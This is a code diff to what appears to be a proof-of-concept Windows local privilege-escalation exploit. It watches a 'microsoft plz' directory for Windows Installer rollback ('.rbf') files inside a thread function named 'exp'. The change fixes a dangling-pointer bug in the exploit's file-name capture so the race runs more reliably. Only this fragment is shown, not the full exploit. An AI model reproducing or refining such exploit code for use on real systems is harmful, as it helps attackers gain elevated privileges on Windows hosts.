@@ -152,7 +152,7 @@ void LockNotepadFile() {
     return;
 }
 
-WCHAR* GetRbfFile(HANDLE hdir) {
+void GetRbfFile(HANDLE hdir, WCHAR* outBuf, DWORD outBufSize) {
 
     FILE_NOTIFY_INFORMATION* fn;
     do {
@@ -165,7 +165,7 @@ WCHAR* GetRbfFile(HANDLE hdir) {
         size_t sz = fn->FileNameLength / sizeof(WCHAR);
         fn->FileName[sz] = '\0';
     } while (wcscmp(PathFindExtension(fn->FileName), L".rbf") != 0);
-    return fn->FileName;
+    wcscpy_s(outBuf, outBufSize, fn->FileName);
 }
 std::wstring _BuildNativePath(std::wstring path) {
     //I am considering any path that start with \ is a native path
@@ -245,9 +245,9 @@ DWORD WINAPI exp(void*) {
     StringCchCat(global_msft_plz, MAX_PATH, L"\\microsoft plz");
     HANDLE hdir = CreateFile(global_msft_plz, GENERIC_READ, ALL_SHARING, NULL, OPEN_EXISTING, FILE_FLAG_BACKUP_SEMANTICS, NULL);
     WCHAR fst[MAX_PATH];
-    wcscpy_s(fst, GetRbfFile(hdir));
+    GetRbfFile(hdir, fst, MAX_PATH);
     do {
-        wcscpy_s(global_fnr, GetRbfFile(hdir));
+        GetRbfFile(hdir, global_fnr, MAX_PATH);
     } while (wcscmp(fst, global_fnr) == 0);
     CloseHandle(hdir);
     HANDLE test;
